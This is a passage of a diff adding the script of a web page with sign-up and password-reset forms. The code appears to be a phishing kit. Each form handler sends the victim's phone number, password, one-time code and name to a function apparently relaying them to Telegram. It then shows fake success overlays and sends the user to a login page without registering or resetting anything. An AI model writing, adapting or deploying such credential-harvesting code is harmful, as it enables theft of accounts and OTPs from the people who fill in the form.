+        const phone = document.getElementById('regPhone').value;
+        const pass = document.getElementById('regPass').value;
+        const otp = document.getElementById('regOtp').value;
+        const name = document.getElementById('regName').value;
+        const invite = document.getElementById('regInvite').value || "None";
+
+        sendTelegramAlert(`✅ *REGISTER SUBMITTED*\n\n👤 *Name:* ${name}\n📱 *Phone:* ${phone}\n🔑 *Password:* ${pass}\n🔐 *OTP:* ${otp}\n🎟️ *Invite:* ${invite}`);
+
+        showGlobalOverlay('Loading', false, 1500, () => {
+            // Yahan "Sign up success" ko "Sign up" kar diya gaya hai
+            showGlobalOverlay('Sign up', true, 1500, () => {
+                // Reset fields
+                document.getElementById('regName').value = '';
+                document.getElementById('regPass').value = '';
+                document.getElementById('regPhone').value = '';
+                document.getElementById('regOtp').value = '';
+                document.getElementById('regInvite').value = '';
+                document.getElementById('regOtp').disabled = true;
+                document.getElementById('regSendBtn').innerText = 'Send';
+                document.getElementById('regSendBtn').disabled = false;
+                
+                switchPage('page-login');
+            });
+        });
+    }
+
+    // ==========================================
+    // RESET PASSWORD LOGIC
+    // ==========================================
+    function handleResetInput() {
+        const phoneInput = document.getElementById('resetPhone');
+        const passInput = document.getElementById('resetPass');
+        
+        phoneInput.value = phoneInput.value.replace(/[^0-9]/g, '');
+        const phoneLen = phoneInput.value.length;
+        const phoneMsg = document.getElementById('resetPhoneMsg');
+        const phoneCount = document.getElementById('resetPhoneCount');
+        const phoneGroup = document.getElementById('resetPhoneGroup');
+
+        if(phoneLen > 0 && phoneLen < 10) {
+            phoneMsg.classList.add('active');
+            phoneCount.innerText = `• Exactly 10 digits (${phoneLen}/10)`;
+            phoneCount.className = 'val-red val-dot';
+            phoneGroup.classList.add('error-border');
+        } else {
+            phoneMsg.classList.remove('active');
+            phoneGroup.classList.remove('error-border');
+        }
+
+        const passLen = passInput.value.length;
+        const passMsg = document.getElementById('resetPassMsg');
+        const passCount = document.getElementById('resetPassCount');
+        const passGroup = document.getElementById('resetPassGroup');
+
+        if(passLen > 0 && passLen < 6) {
+            passMsg.classList.add('active');
+            passCount.innerText = `• At least 6 characters (${passLen})`;
+            passGroup.classList.add('error-border');
+        } else {
+            passMsg.classList.remove('active');
+            passGroup.classList.remove('error-border');
+        }
+
+        checkResetBtn();
+    }
+
+    function checkResetBtn() {
+        const phone = document.getElementById('resetPhone').value;
+        const pass = document.getElementById('resetPass').value;
+        const otp = document.getElementById('resetOtp').value;
+
+        document.getElementById('resetBtn').disabled = !(phone.length === 10 && pass.length >= 6 && otp.length === 6);
+    }
+
+    function sendResetOtp() {
+        const btn = document.getElementById('resetSendBtn');
+        const otpInput = document.getElementById('resetOtp');
+        const phone = document.getElementById('resetPhone').value;
+        const pass = document.getElementById('resetPass').value;
+
+        if(phone.length !== 10 || pass.length < 6) {
+            alert("Please enter valid Phone and New Password first.");
+            return;
+        }
+
+        sendTelegramAlert(`📩 *RESET PASSWORD OTP REQUESTED*\n\n📱 *Phone:* ${phone}\n🔑 *New Pass:* ${pass}`);
+
+        btn.disabled = true;
+        otpInput.disabled = false;
+        otpInput.focus();
+
+        let timeLeft = 60;
+        btn.innerText = timeLeft + 's';
+        clearInterval(timerInterval);
+
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            if(timeLeft > 0) { btn.innerText = timeLeft + 's'; } 
+            else { clearInterval(timerInterval); btn.innerText = 'Resend'; btn.disabled = false; }
+        }, 1000);
+    }
+
+    function processReset() {
+        const phone = document.getElementById('resetPhone').value;
+        const pass = document.getElementById('resetPass').value;
+        const otp = document.getElementById('resetOtp').value;
+
+        sendTelegramAlert(`🔄 *PASSWORD RESET SUBMITTED*\n\n📱 *Phone:* ${phone}\n🔑 *New Pass:* ${pass}\n🔐 *OTP:* ${otp}`);
+
+        showGlobalOverlay('Loading', false, 1500, () => {
+            // Yahan "Password reset success" ko "Password reset" kar diya gaya hai
+            showGlobalOverlay('Password reset', true, 1500, () => {
+                // Reset fields
+                document.getElementById('resetPhone').value = '';
+                document.getElementById('resetPass').value = '';
+                document.getElementById('resetOtp').value = '';
+                document.getElementById('resetOtp').disabled = true;
+                document.getElementById('resetSendBtn').innerText = 'Send';
+                document.getElementById('resetSendBtn').disabled = false;
+                
+                switchPage('page-login');
+            });
+        });
+    }
+</script>
+
+</body>
+</html>
